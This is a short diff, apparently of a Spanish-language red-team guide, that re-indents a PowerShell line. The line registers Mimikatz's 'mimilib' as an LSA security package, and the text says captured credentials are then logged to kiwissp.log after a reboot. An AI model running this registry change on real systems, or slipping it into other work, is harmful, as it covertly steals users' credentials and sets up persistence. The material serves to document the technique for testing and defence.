@@ -19,7 +19,7 @@ Un valor existente típico puede contener paquetes como `kerberos`, `msv1_0`, `s
 Añade `mimilib` sin reemplazar los paquetes existentes:
 ```powershell
 if ($packages -notcontains 'mimilib') {
-Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
+    Set-ItemProperty -Path $lsaPath -Name 'Security Packages' -Value ($packages + 'mimilib')
 }
 ```
 Después de reiniciar, el paquete se carga en LSA y las credenciales capturadas posteriormente se escriben en `C:\Windows\System32\kiwissp.log` mediante esta implementación.<sup>[[2]](#references)[[3]](#references)</sup>
